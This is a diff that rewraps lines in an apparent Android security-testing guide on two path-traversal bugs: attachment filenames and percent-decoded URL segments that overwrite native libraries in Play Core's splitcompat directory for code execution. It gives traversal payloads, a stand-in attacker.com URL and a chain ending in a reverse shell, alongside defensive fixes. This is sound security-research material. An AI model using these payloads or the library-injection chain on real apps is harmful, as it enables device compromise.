@@ -4,8 +4,12 @@
 
 Two patterns:
 
-1. **V1 — Attachment filename:** attacker controls shared attachment filename; app concatenates onto base path → `../` writes to arbitrary paths.
-2. **V2 — `Uri.getLastPathSegment()` traversal:** exported intent accepts HTTP/HTTPS URLs, uses `getLastPathSegment()` for filename (URL-decodes → smuggle `../` via `%2F`). With Play Core dynamic delivery, traversal overwrites native `.so` in `splitcompat/` → RCE.
+1. **V1 — Attachment filename:** attacker controls shared attachment filename;
+   app concatenates onto base path → `../` writes to arbitrary paths.
+2. **V2 — `Uri.getLastPathSegment()` traversal:** exported intent accepts
+   HTTP/HTTPS URLs, uses `getLastPathSegment()` for filename (URL-decodes →
+   smuggle `../` via `%2F`). With Play Core dynamic delivery, traversal
+   overwrites native `.so` in `splitcompat/` → RCE.
 
 - V1 Severity: P2–P3 (file write)
 - V2 Severity: P1 (RCE via native lib injection)
@@ -22,11 +26,13 @@ Two patterns:
 
 **V2:**
 
-- Exported activity/receiver accepts `android.intent.action.VIEW` with `http://`/`https://`
+- Exported activity/receiver accepts `android.intent.action.VIEW` with
+  `http://`/`https://`
 - Download/save calls `Uri.getLastPathSegment()` for filename
 - No sanitization of `../`, `%2F`, `%5C` before path construction
 - Uses Play Core dynamic delivery (`splitcompat/`) loading `.so` from there
-- Static: `getLastPathSegment()` in download/save code (JADX/apktool); `files/splitcompat/<id>/native-libraries/` in dynamic loading code
+- Static: `getLastPathSegment()` in download/save code (JADX/apktool);
+  `files/splitcompat/<id>/native-libraries/` in dynamic loading code
 
 ---
 
@@ -63,7 +69,8 @@ If app normalizes client-side, use Caido to inject traversal in filename field.
 ### PoC Steps
 
 1. Open target messaging app on attacker device.
-2. Craft filename `../../../PathTraversal/code.txt`. If client normalizes, modify via Caido.
+2. Craft filename `../../../PathTraversal/code.txt`. If client normalizes,
+   modify via Caido.
 3. Send attachment to victim.
 4. Victim downloads.
 5. Verify: NOT in `/storage/emulated/0/Download/`; at traversal target.
@@ -72,7 +79,9 @@ If app normalizes client-side, use Caido to inject traversal in filename field.
 
 ## Variant 2: `Uri.getLastPathSegment()` Percent-Decode Traversal to RCE
 
-`getLastPathSegment()` returns final component after URL-decoding. For `https://attacker.com/x/..%2F..%2Ffile.pdf` → returns `../../file.pdf`. App using directly as filename → `%2F` bypasses raw-URL checks.
+`getLastPathSegment()` returns final component after URL-decoding. For
+`https://attacker.com/x/..%2F..%2Ffile.pdf` → returns `../../file.pdf`. App
+using directly as filename → `%2F` bypasses raw-URL checks.
 
 **Vulnerable pattern:**
 
@@ -104,7 +113,8 @@ Apps using Play Core load native libs from:
 /data/data/<package>/files/splitcompat/<id>/native-libraries/<FeatureModule>.config.arm64_v8a/
 ```
 
-**Chain:** URL traversal writes malicious `.so` → trigger feature → module loads → RCE.
+**Chain:** URL traversal writes malicious `.so` → trigger feature → module loads
+→ RCE.
 
 **HTML trigger:**
 
@@ -137,11 +147,15 @@ String safeName = rawName.replaceAll(FILE_NAME_RESERVED_CHARACTER, "_");
 
 ## Validation
 
-**V1:** Send `../../../PathTraversal/proof.txt` → verify at `/storage/emulated/0/PathTraversal/proof.txt`.
+**V1:** Send `../../../PathTraversal/proof.txt` → verify at
+`/storage/emulated/0/PathTraversal/proof.txt`.
 
-**V2:** Build malicious `.so` for correct ABI → host on web server → HTML trigger on victim → confirm file at `splitcompat/` path → trigger Play Core feature → reverse shell.
+**V2:** Build malicious `.so` for correct ABI → host on web server → HTML
+trigger on victim → confirm file at `splitcompat/` path → trigger Play Core
+feature → reverse shell.
 
-Safe PoC: write innocuous marker to `splitcompat/`, confirm presence, stop short of loading.
+Safe PoC: write innocuous marker to `splitcompat/`, confirm presence, stop short
+of loading.
 
 | Variant | Primitive | Impact |
 |---------|-----------|--------|
@@ -152,7 +166,8 @@ Safe PoC: write innocuous marker to `splitcompat/`, confirm presence, stop short
 
 ## Key Takeaways
 
-1. `Uri.getLastPathSegment()` URL-decodes — `%2F` → `/`. Not safe for path construction.
+1. `Uri.getLastPathSegment()` URL-decodes — `%2F` → `/`. Not safe for path
+   construction.
 2. Canonicalize + bound-check:
 
    ```java
@@ -164,6 +179,8 @@ Safe PoC: write innocuous marker to `splitcompat/`, confirm presence, stop short
    }
    ```
 
-3. Apps using `splitcompat/` for native lib delivery = security-sensitive escalation surface.
+3. Apps using `splitcompat/` for native lib delivery = security-sensitive
+   escalation surface.
 4. Scoped storage (Android 10+) limits V1, not V2 (targets private `files/`).
-5. Exported activities accepting arbitrary URLs = attack surface. Intent-accessible download flows warrant traversal testing.
+5. Exported activities accepting arbitrary URLs = attack surface.
+   Intent-accessible download flows warrant traversal testing.
